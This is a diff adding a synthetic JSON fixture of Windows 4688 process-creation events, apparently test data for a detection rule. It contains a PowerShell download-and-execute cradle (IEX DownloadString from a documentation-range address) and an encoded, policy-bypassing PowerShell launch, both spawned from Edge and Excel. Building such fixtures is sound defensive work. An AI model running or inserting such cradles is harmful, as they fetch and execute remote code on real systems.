@@ -1,0 +1,38 @@
+{
+  "description": "Edge starts powershell.exe with a download-and-execute cradle pointing at a documentation-range address.",
+  "provenance": "synthetic: hand-written in the shape of real 4688 events",
+  "tables": {
+    "SecurityEvent": [
+      {
+        "TimeGenerated": "2026-11-20T20:10:00Z",
+        "Computer": "LAB-WIN11",
+        "EventID": 4688,
+        "Activity": "4688 - A new process has been created.",
+        "Account": "LAB\\labuser",
+        "SubjectUserName": "labuser",
+        "SubjectDomainName": "LAB",
+        "NewProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "NewProcessId": "0x1b88",
+        "ParentProcessName": "C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe",
+        "ProcessId": "0x0f10",
+        "Process": "powershell.exe",
+        "CommandLine": "powershell.exe -c \"IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.45/stage.txt')\""
+      },
+      {
+        "TimeGenerated": "2026-11-20T20:20:00Z",
+        "Computer": "LAB-WIN11",
+        "EventID": 4688,
+        "Activity": "4688 - A new process has been created.",
+        "Account": "LAB\\labuser",
+        "SubjectUserName": "labuser",
+        "SubjectDomainName": "LAB",
+        "NewProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "NewProcessId": "0x1c10",
+        "ParentProcessName": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
+        "ProcessId": "0x0f10",
+        "Process": "powershell.exe",
+        "CommandLine": "powershell -ExecutionPolicy Bypass -EncodedCommand VwByAGkAdABlAC0ASABvAHMAdAAgACcAbABhAGIAIAB0AGUAcwB0ACAAcwB0AHIAaQBuAGcAIAB0AGgAYQB0ACAAaQBzACAAbABvAG4AZwAgAGUAbgBvAHUAZwBoACAAdABvACAAbABvAG8AawAgAGUAbgBjAG8AZABlAGQAJwA="
+      }
+    ]
+  }
+}
